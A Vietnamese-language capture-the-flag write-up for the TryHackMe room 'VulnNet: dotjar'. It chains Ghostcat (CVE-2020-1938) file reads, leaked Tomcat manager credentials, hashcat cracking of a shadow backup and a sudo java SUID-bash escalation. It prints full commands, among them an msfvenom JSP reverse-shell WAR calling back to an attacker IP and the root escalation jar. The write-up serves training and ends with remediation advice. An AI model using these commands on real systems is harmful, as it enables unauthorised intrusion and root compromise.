@@ -1,0 +1,147 @@
+---
+title: 'VulnNet: dotjar'
+description: 'Cổng AJP lộ của Tomcat bị khai thác bằng Ghostcat (CVE-2020-1938) để đọc web.xml và làm lộ credential manager; một WAR reverse shell cho foothold, một shadow backup ai cũng đọc được crack ra một SSH user, và sudo java -jar bất kỳ jar nào cho một SUID-bash root.'
+date: 2026-03-01
+platform: tryhackme
+room: 'VulnNet: dotjar'
+roomUrl: 'https://tryhackme.com/room/vulnnetdotjar'
+difficulty: medium
+tags:
+  - 'web'
+  - 'cve'
+  - 'rce'
+  - 'password-cracking'
+  - 'sudo'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'arbitrary file read'
+  - 'hardcoded credentials'
+  - 'authenticated remote code execution'
+  - 'weak credentials'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "VulnNet: dotjar" trên TryHackMe. Một Apache Tomcat với AJP connector lộ gục trước Ghostcat (CVE-2020-1938): đọc_ _`web.xml`_ _làm lộ credential manager, một WAR reverse shell cho ta một shell, một shadow backup ai cũng đọc được crack ra một SSH user, và một luật_ _`sudo java -jar _.jar`\* _cho phép chạy jar của chính ta để SUID bash và lên root._
+
+> VulnNet: dotjar là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Cả hai flag và mọi credential khôi phục được hiển thị dưới dạng `THM{<redacted>}` / `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Apache **Tomcat 9.0.30** với **AJP** connector trên 8009 → **Ghostcat (CVE-2020-1938)** đọc `/WEB-INF/web.xml`, nơi nhúng **credential manager** **`webdev`** → xác thực vào `/manager/text` và **deploy một WAR reverse shell** → shell dưới `web` → `linpeas` tìm thấy một `/var/backups/shadow-backup-alt.gz` ai cũng đọc được → crack hash SHA-512 của `jdk-admin` (`hashcat -m 1800` + rockyou) → SSH thành **jdk-admin** (user flag) → `sudo -l` cho phép `/usr/bin/java -jar *.jar` dưới root → biên dịch một jar chạy `chmod +s /bin/bash` → `/bin/bash -p` để lên **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy SSH, AJP connector của Tomcat, và cổng HTTP của Tomcat:
+
+```text
+22/tcp   open  ssh    OpenSSH 8.2p1 Ubuntu
+8009/tcp open  ajp13  Apache Jserv (Protocol v1.3)
+8080/tcp open  http   Apache Tomcat 9.0.30
+```
+
+Tomcat 9.0.30 với AJP (8009) lộ là thiết lập **Ghostcat** kinh điển.
+
+### **Lỗ hổng**
+
+Ghostcat (CVE-2020-1938) lạm dụng sự tin tưởng của giao thức AJP để đọc — và trong một số cấu hình, include — các file bên trong web application. Ở đây nó đọc `WEB-INF/web.xml`, mà một lập trình viên nhét credential manager Tomcat vào. Từ đó là một Tomcat manager RCE đã xác thực chuẩn.
+
+<Callout type="insight">
+
+Chuỗi xoay quanh hai thói quen xấu xếp lên CVE: **AJP lộ ra mạng** (Ghostcat cho bất kỳ ai đọc `web.xml`), và **credential hardcoded trong** **`web.xml`**. Bản thân Ghostcat “chỉ” là đọc file — nhưng khi file bạn đọc được chứa mật khẩu manager, đọc file biến thành thực thi mã qua một WAR deploy.
+
+</Callout>
+
+### **Bước 1 — Ghostcat đọc web.xml → làm lộ creds manager**
+
+```text
+msf > use auxiliary/admin/http/tomcat_ghostcat
+msf > set RHOSTS $IP    # RPORT 8009, FILENAME /WEB-INF/web.xml
+msf > run
+# <web-app> ... developer access: webdev:<redacted> ...
+```
+
+### **Bước 2 — Tomcat manager deploy WAR → reverse shell (web)**
+
+GUI manager bị chặn, nhưng text interface chấp nhận credential bị lộ. Dựng một WAR reverse shell, deploy nó, và kích hoạt:
+
+```text
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=$ATTACKER_IP LPORT=4444 -f war -o revshell.war
+curl --upload-file revshell.war -H "Authorization: Basic <redacted>" \
+  "http://$IP:8080/manager/text/deploy?path=/revshell1"
+nc -lvnp 4444
+curl http://$IP:8080/revshell1/<jsp-name>.jsp   # -> shell as web
+```
+
+### **Bước 3 — shadow backup → crack → SSH thành jdk-admin (user flag)**
+
+`linpeas` đánh dấu một shadow backup ai cũng đọc được. Giải nén nó và crack một hash user:
+
+```text
+gunzip -c /var/backups/shadow-backup-alt.gz   # root/jdk-admin/web SHA-512 hashes
+hashcat -m 1800 -a 0 jdk_admin_hash.txt rockyou.txt   # jdk-admin : <redacted>
+ssh jdk-admin@$IP
+jdk-admin@...:~$ cat user.txt   # THM{<redacted>}
+```
+
+### **Bước 4 — sudo java -jar → SUID bash → root**
+
+```text
+jdk-admin@...:~$ sudo -l
+# (root) /usr/bin/java -jar *.jar
+```
+
+Ta chạy được _bất kỳ_ jar nào dưới root. Biên dịch một jar SUID bash, rồi vào một root shell:
+
+```text
+// Main.java
+Process process = Runtime.getRuntime().exec("chmod +s /bin/bash");
+```
+
+```text
+javac Main.java && jar cfe Main.jar Main Main.class
+sudo /usr/bin/java -jar Main.jar      # Success! -> /bin/bash is now SUID root
+/bin/bash -p                          # whoami -> root
+# cat /root/root.txt -> THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một kẻ tấn công chưa xác thực đọc file webapp tuỳ ý qua Ghostcat (CVE-2020-1938), khôi phục credential manager Tomcat hardcoded, và deploy một WAR để thực thi mã từ xa. Một shadow backup ai cũng đọc được và một mật khẩu yếu leo thang lên một user tương tác, và một luật `sudo java -jar *.jar` không giới hạn cho root đầy đủ — xâm phạm hoàn toàn host.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Vá Tomcat** (9.0.31+) và **tắt hoặc firewall AJP connector** nếu không dùng; đặt `requiredSecret` cho AJP.
+- **Không bao giờ hardcode credential trong** **`web.xml`**; dùng secrets manager và xoay mật khẩu bị lộ.
+- **Không để shadow backup ai cũng đọc được.** Giới hạn `/var/backups` và lưu backup đã mã hoá.
+- **Sửa luật sudo.** `java -jar *.jar` dưới root tương đương một root shell; giới hạn sudo vào một jar cụ thể, tin cậy với đường dẫn tuyệt đối, hoặc gỡ bỏ nó.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **AJP lộ = Ghostcat.** Tomcat 9.0.30 với 8009 mở là một primitive đọc file tức thì.
+- **Đọc file + bí mật trong config = RCE.** Mật khẩu `web.xml` bị lộ biến Ghostcat thành một WAR deploy manager.
+- **Backup ai cũng đọc được là món quà.** Một shadow backup là đường thẳng tới login crack được.
+- **`sudo ... *.jar`** **là root.** Bất kỳ wildcard nào cho bạn cung cấp code được thực thi là một leo thang đặc quyền.
+
+VulnNet: dotjar là một chuỗi CVE-tới-root gọn gàng, mỗi cấu hình sai khuếch đại cái trước. Cảm ơn đã đọc.
